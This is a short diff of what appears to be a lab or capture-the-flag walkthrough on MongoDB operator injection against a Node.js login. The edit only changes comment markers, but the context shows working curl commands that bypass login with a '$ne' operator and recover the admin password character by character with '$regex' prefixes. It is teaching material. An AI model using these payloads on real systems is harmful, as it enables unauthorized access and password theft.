@@ -85,7 +85,7 @@ Invalid credentials
 Since this appears to be a Node.js application (common for NoSQL databases), let's test for MongoDB operator injection. Express's `urlencoded` parser with `extended: true` allows nested object parameters:
 
 ```bash
-## Test if the app accepts MongoDB query operators
+# Test if the app accepts MongoDB query operators
 curl -X POST http://localhost:8080/login \
   -d "username=admin" \
   -d "password[\$ne]=wrong" \
@@ -142,13 +142,13 @@ If you see `Location: /admin/dashboard`, the password starts with `'Y'`.
 Continue building the prefix:
 
 ```bash
-## Test second character
+# Test second character
 curl -X POST http://localhost:8080/login \
   -d "username=admin" \
   -d "password[\$regex]=^Y0" \
   -i | grep -i location
 
-## Test third character
+# Test third character
 curl -X POST http://localhost:8080/login \
   -d "username=admin" \
   -d "password[\$regex]=^Y0U" \
